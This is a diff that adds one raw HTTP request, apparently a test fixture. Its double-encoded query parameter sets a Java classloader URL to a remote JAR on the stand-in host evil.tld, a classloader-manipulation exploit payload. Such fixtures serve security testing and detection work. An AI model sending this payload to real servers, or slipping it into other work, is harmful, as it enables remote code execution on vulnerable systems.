@@ -1,0 +1,4 @@
+GET /a?id=class.classLoader.urls%255B0%255D%253Dhttp%253A%252F%252Fevil.tld%252Fx.jar HTTP/1.1
+Host: demo.example.com
+Connection: close
+
